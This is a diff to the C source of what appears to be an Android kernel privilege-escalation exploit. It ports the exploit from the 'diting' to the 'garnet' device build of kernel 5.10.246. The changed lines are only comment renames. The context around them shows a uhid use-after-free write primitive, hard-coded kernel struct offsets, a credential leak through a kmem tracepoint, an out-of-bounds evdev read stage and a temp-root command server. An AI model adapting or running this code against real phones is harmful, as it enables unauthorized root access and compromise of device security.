@@ -60,7 +60,7 @@
  * Every target is reached through the direct vals pointer, so the old
  * anchor search and the 24-byte evdev record chain are not needed.
  *
- * Offsets are for the diting 5.10.246 device build (vmlinux .symtab +
+ * Offsets are for the garnet 5.10.246 device build (vmlinux .symtab +
  * disassembly):
  * uhid_device: input_buf@80 (size@84, data@86), waitq@4464,
  *   qlock@4488, head@4492, tail@4493, outq@4496, worker@9216.
@@ -153,7 +153,7 @@
 /* stage 2: cred leak through the kmem tracepoint. */
 #define TR_PATH "/sys/kernel/tracing"
 #define TR_PAGE 4096UL
-/* diting 5.10.246 release (5.10.246-android12-9-00021-gc9ff65e4f0d7-
+/* garnet 5.10.246 release (5.10.246-android12-9-00021-gc9ff65e4f0d7-
  * ab15866348): sizeof(struct cred) = 168 (0xa8), cred->security at +120
  * (0x78).  The profile's trace.gfp (offset 20, size 4) is for page-alloc
  * tracing; this cred/blob trace path does not use it. */
@@ -1919,7 +1919,7 @@ static int direct_uaf_write_verified_ex(unsigned long long target,
             goto out;
         g_uaf_trigger_ts_ms = now_ms();
     }
-    /* diting 5.10.246 uhid_char_write calls hid_input_report()
+    /* garnet 5.10.246 uhid_char_write calls hid_input_report()
      * synchronously (vmlinux disassembly), so the vals[] store has landed
      * before write() returns.  Keep one short sesame-style guard instead
      * of the old fixed 150 ms sleep before teardown. */
@@ -2022,7 +2022,7 @@ static void ksu_child_stage(void) {
 }
 
 
-/* --- diting temp-root command server -------------------------------- */
+/* --- garnet/diting temp-root command server ------------------------- */
 #include <stdarg.h>
 #include <sys/prctl.h>
 #include <sys/syscall.h>
@@ -3238,7 +3238,7 @@ int main(int argc, char **argv) {
     if (argc > 1 && !strcmp(argv[1], "wait"))
         return wait_child_main();
 
-    /* diting: leak-only stage (validates the ToolSerial OOB + evdev read
+    /* garnet/diting: leak-only stage (validates the ToolSerial OOB + evdev read
      * before any kernel write). */
     if (argc > 1 && !strcmp(argv[1], "rootserver"))
         return rootserver_main();
@@ -3273,7 +3273,7 @@ int main(int argc, char **argv) {
                worker, slide);
         return 0;
     }
-    /* diting: tracefs trigger smoke test. */
+    /* garnet/diting: tracefs trigger smoke test. */
     if (argc > 1 && !strcmp(argv[1], "trace")) {
         int rc = trace_prepare();
 
